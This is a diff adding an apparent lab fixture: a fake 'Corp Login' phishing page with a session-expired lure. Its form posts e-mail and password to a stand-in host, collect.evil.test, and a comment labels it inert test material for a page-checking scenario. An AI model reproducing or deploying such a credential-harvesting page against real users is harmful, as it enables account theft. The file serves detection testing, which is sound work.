@@ -1,0 +1,16 @@
+<!DOCTYPE html>
+<!-- LAB ONLY, inert: a fake sign-in page for the pagecheck scenario. The
+     form posts to collect.evil.test, which does not exist in the lab DNS;
+     nothing typed here goes anywhere. -->
+<html lang="en">
+<head><meta charset="utf-8"><title>Corp Login: sign in</title></head>
+<body>
+<h1>Corp Login</h1>
+<p>Your session has expired. Sign in again to keep access to your mailbox.</p>
+<form method="post" action="http://collect.evil.test/submit">
+  <label>E-mail <input type="email" name="user"></label>
+  <label>Password <input type="password" name="pass"></label>
+  <button type="submit">Sign in</button>
+</form>
+</body>
+</html>
